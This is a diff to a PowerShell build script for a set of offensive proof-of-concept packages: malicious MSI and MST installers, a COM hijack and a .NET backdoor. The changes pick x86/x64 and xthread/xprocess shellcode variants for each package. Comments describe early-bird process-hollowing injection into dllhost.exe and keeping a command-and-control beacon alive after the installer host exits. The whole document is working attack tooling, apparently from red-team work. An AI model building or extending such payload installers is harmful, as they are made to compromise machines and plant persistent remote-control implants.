@@ -10,6 +10,31 @@ param(
 $ErrorActionPreference = "Stop"
 $baseDir = Split-Path -Parent $PSScriptRoot
 
+# Earlybird POCs need xthread shellcode; createthread POCs need xprocess.
+# Auto-derive variants from -Shellcode path (e.g. http8080_x64.xprocess.bin):
+#   x86:     s/x64/x86/
+#   xthread: s/xprocess/xthread/
+$scX64xp = $Shellcode
+$scX86xp = if ($Shellcode) { $Shellcode -replace '_x64\.', '_x86.' } else { $null }
+$scX64xt = if ($Shellcode) { $Shellcode -replace '\.xprocess\.', '.xthread.' } else { $null }
+$scX86xt = if ($Shellcode) { ($Shellcode -replace '_x64\.', '_x86.') -replace '\.xprocess\.', '.xthread.' } else { $null }
+
+if ($Shellcode) {
+    foreach ($p in @($scX86xp, $scX64xt, $scX86xt)) {
+        if ($p -and -not (Test-Path $p)) {
+            Write-Warning "Derived shellcode not found: $p"
+        }
+    }
+}
+
+# Earlybird POCs use process-hollowing injection (need xthread so beacon lives in injected process)
+# Createthread POCs run shellcode in-process (xprocess spawns child that survives)
+# Earlybird: beacon injected into separate dllhost.exe (needs xthread)
+# .NET CA POCs use createthread instead (earlybird fails from Session 0)
+# but still need xthread since the host rundll32 dies after CA returns
+$earlybirdPocs = @("1-exe", "2-jscript")
+$xthreadPocs = @("1-exe", "2-jscript", "4-dotnet", "7-dotnet-backdoor")
+
 $pocs = @(
     @{ Type = "MSI"; Name = "1-exe" }
     @{ Type = "MSI"; Name = "2-jscript" }
@@ -41,7 +66,12 @@ foreach ($poc in $pocs) {
     $buildArgs = @{}
 
     if ($poc.Name -ne "6-com-hijack" -and $Shellcode) {
-        $buildArgs["Shellcode"] = $Shellcode
+        $needsXthread = $poc.Name -in $xthreadPocs
+        $isX86 = $poc.Name -eq "2-jscript"
+        if ($isX86 -and $needsXthread) { $buildArgs["Shellcode"] = $scX86xt }
+        elseif ($isX86)                { $buildArgs["Shellcode"] = $scX86xp }
+        elseif ($needsXthread)         { $buildArgs["Shellcode"] = $scX64xt }
+        else                           { $buildArgs["Shellcode"] = $scX64xp }
     }
 
     if ($poc.Type -eq "MST" -or $poc.Name -eq "7-dotnet-backdoor") {
